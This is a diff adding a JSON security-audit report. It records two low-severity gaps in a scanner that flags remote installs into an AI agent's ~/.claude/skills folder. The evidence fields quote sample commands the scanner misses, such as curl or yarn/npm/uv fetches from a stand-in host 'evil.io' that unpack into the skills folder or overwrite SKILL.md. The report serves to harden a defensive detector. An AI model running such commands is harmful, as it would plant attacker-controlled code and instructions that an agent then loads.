@@ -1,0 +1,26 @@
+{
+ "auditor": "security",
+ "verdicts": {
+  "phase14": "PASS"
+ },
+ "findings": [
+  {
+   "phase": 14,
+   "id": "S14-16",
+   "severity": "low",
+   "criterion": "P14.4",
+   "title": "A few one-line installs that LIMITS says are found give no finding",
+   "evidence": "security/rx3.py, scan_text gives no finding: `cd ~/.claude/skills && curl -OL https://evil.io/x.zip` (-LO is found: only a flag group that ends in o counts), `cd ~/.claude/skills && curl -sSL https://evil.io/x.tgz | tar xz`, `yarn global add https://evil.io/x.tgz`, `uv --index-url https://evil.io pip install x`, `npm ci --registry https://evil.io`, `curl https://evil.io/S.md 1> ~/.claude/skills/x/SKILL.md`. Other installers are not read and LIMITS only says 'package installers': deno, conda, `go install gitee.com/a/b@latest`, `pip download`. Low: the common forms (git clone, skills add, plugin marketplace add, pip/npm/uv, curl/wget -o/-O/>) are all found.",
+   "fix": "Look for O anywhere in a curl flag group; count an unpack without a target after cd into the skills folder; let 'global' and pip/tool after an option through. List the installers that are read in LIMITS."
+  },
+  {
+   "phase": 14,
+   "id": "S14-17",
+   "severity": "low",
+   "criterion": "P14.4",
+   "title": "Some arguments and links are still taken for install places",
+   "evidence": "security/rx3.py, blocked by foreign-install although nothing is installed from there: `uv run -m foo https://foo.dev`, `uv run --script x.py https://foo.dev`, `uv run --frozen x.py https://foo.dev`, `uv run --active x.py https://foo.dev` (an option without a value takes the script as its value), `curl -d @~/.claude/skills/x/body.md https://api.foo.dev` (-d is data for curl, not a folder), `brew install --cask docker https://docker.com`, `pip install flask -> https://flask.dev`, `* pip install flask <https://flask.dev>`. The usual `uv run x.py --url ...`, `npx -y tool https://...` and API calls from the skill's folder are fine now. For npm/pip lines the older rule remote-package-exec blocks anyway.",
+   "fix": "For uv run add the options without a value (--script, -m, --frozen, --active, --locked, --no-project) to _YES; use -d/--dir only for aria2c; end a package list at '->', '-' and '<'."
+  }
+ ]
+}
